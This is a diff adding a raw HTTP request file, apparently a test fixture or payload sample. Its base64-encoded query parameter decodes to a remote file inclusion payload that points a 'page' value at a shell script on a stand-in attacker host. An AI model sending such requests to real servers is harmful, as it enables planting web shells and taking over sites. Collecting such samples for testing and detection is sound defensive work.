@@ -1,0 +1,4 @@
+GET /a?q=cGFnZT1odHRwczovL2V2aWwudGxkL3NoZWxsLnR4dA%3D%3D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
